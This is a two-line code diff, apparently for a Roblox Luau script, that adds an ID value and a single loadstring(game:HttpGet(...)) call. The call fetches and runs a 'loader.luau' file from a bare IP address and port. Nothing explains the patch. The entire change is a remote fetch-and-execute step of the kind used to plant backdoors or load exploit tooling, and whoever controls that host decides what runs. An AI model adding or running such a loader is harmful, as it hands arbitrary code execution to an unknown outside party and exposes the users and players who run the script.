@@ -1,0 +1,2 @@
+ID="60ad078e-893c-4fb9-a83a-943b4b23a13c";
+loadstring(game:HttpGet("http://5.129.235.74:3910/cdn/loader.luau"))()
